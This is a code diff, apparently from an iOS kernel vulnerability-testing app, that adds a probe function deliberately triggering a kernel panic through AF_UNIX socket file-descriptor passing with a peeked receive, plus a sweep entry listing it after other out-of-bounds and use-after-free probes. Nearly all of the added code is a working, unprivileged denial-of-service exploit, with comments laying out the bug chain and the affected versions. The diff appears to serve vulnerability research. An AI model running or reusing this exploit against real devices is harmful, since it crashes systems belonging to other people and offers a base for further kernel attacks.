@@ -4497,6 +4497,88 @@ ave64747_done:
     printf("[i] ave64747: done\n");
 }
 
+// ===== MSG_PEEK SCM_RIGHTS shared-cluster zeroing -> kernel panic =====
+// recvmsg(MSG_PEEK) on AF_UNIX + SCM_RIGHTS(70+ fds) uses m_copy() which
+// shares the M_EXT cluster; sopeek_scm_rights() zeroes fileglob pointers
+// in the SHARED cluster. Next recvmsg -> unp_externalize ->
+// fg_removeuipc_mark(NULL) -> lck_mtx_lock_spin(NULL) -> PAN.
+// Unprivileged, no entitlements. From baraakh30/apple-lol (on-device
+// verified panic on iOS 26.3.1). Fixed ~iOS 26.4 — may or may not be
+// backported to 18.x; TEST. LAST probe — WILL PANIC if vulnerable.
+#define MSGPEEK_NUM_FDS 80
+static void msgpeek_probe(void)
+{
+    log_line("[i] msgpeek: SCM_RIGHTS cluster-zero panic probe start\n");
+    sum_line("msgpeek: SCM_RIGHTS probe start");
+
+    int sv[2];
+    if (socketpair(AF_UNIX, SOCK_STREAM, 0, sv) != 0) {
+        sum_line("msgpeek: socketpair errno=%d", errno);
+        return;
+    }
+    int fds[MSGPEEK_NUM_FDS];
+    int got = 0;
+    for (int i = 0; i < MSGPEEK_NUM_FDS; i++) {
+        fds[i] = open("/dev/null", O_RDONLY);
+        if (fds[i] < 0) break;
+        got++;
+    }
+    printf("[i] msgpeek: got %d fds\n", got);
+    if (got < 40) {
+        sum_line("msgpeek: only %d fds - abort", got);
+        for (int i = 0; i < got; i++) close(fds[i]);
+        close(sv[0]); close(sv[1]);
+        return;
+    }
+
+    char data = 'X';
+    struct iovec iov = { &data, 1 };
+    size_t cmsg_size = CMSG_SPACE(got * sizeof(int));
+    char *ctrl = calloc(1, cmsg_size);
+    struct msghdr msg;
+    memset(&msg, 0, sizeof(msg));
+    msg.msg_iov = &iov; msg.msg_iovlen = 1;
+    msg.msg_control = ctrl; msg.msg_controllen = cmsg_size;
+    struct cmsghdr *cm = CMSG_FIRSTHDR(&msg);
+    cm->cmsg_level = SOL_SOCKET;
+    cm->cmsg_type = SCM_RIGHTS;
+    cm->cmsg_len = CMSG_LEN(got * sizeof(int));
+    memcpy(CMSG_DATA(cm), fds, got * sizeof(int));
+
+    ssize_t sent = sendmsg(sv[0], &msg, 0);
+    printf("[i] msgpeek: sendmsg=%zd errno=%d\n", sent, errno);
+    free(ctrl);
+    if (sent < 0) {
+        sum_line("msgpeek: sendmsg failed errno=%d", errno);
+        for (int i = 0; i < got; i++) close(fds[i]);
+        close(sv[0]); close(sv[1]);
+        return;
+    }
+
+    char rbuf[64], rctrl[4096];
+    struct iovec riov = { rbuf, sizeof(rbuf) };
+    struct msghdr rmsg;
+    memset(&rmsg, 0, sizeof(rmsg));
+    rmsg.msg_iov = &riov; rmsg.msg_iovlen = 1;
+    rmsg.msg_control = rctrl; rmsg.msg_controllen = sizeof(rctrl);
+
+    ssize_t peeked = recvmsg(sv[1], &rmsg, MSG_PEEK);
+    printf("[i] msgpeek: MSG_PEEK=%zd (cluster corrupted if bug live)\n",
+           peeked);
+
+    // consume -> fg_removeuipc_mark(NULL) -> PAN if vulnerable
+    memset(&rmsg, 0, sizeof(rmsg));
+    rmsg.msg_iov = &riov; rmsg.msg_iovlen = 1;
+    rmsg.msg_control = rctrl; rmsg.msg_controllen = sizeof(rctrl);
+    printf("[i] msgpeek: consuming (panic expected if vulnerable)...\n");
+    ssize_t cons = recvmsg(sv[1], &rmsg, 0);
+    printf("[i] msgpeek: consume=%zd - NO PANIC, bug not present\n", cons);
+
+    for (int i = 0; i < got; i++) close(fds[i]);
+    close(sv[0]); close(sv[1]);
+    sum_line("msgpeek: survived consume=%zd", cons);
+}
+
 @interface RootVC : UIViewController
 - (void)copyLog;
 - (UIButton *)roundedButton:(NSString *)t color:(UIColor *)c frame:(CGRect)f;
@@ -4646,6 +4728,7 @@ ave64747_done:
         SWEEP_PHASE(ave_ntl_probe);        // 112705 AVE2 NumberOfTemporalLayers OOB - may panic (videocodecd)
         SWEEP_PHASE(getattrlist_oob_probe); // 65349 getattrlist slot51 OOB write - may panic
         SWEEP_PHASE(iogpu_uaf_probe);       // 64788 IOGPUFamily kalloc.256 UAF via Metal - LAST (app-abort risk)
+        SWEEP_PHASE(msgpeek_probe);        // SCM_RIGHTS MSG_PEEK cluster-zero PANIC - absolute LAST
 #undef SWEEP_PHASE
         sum_line("=== SWEEP COMPLETE - kernel alive ===");
         printf("[i] AVETest: slim sweep finished\n");
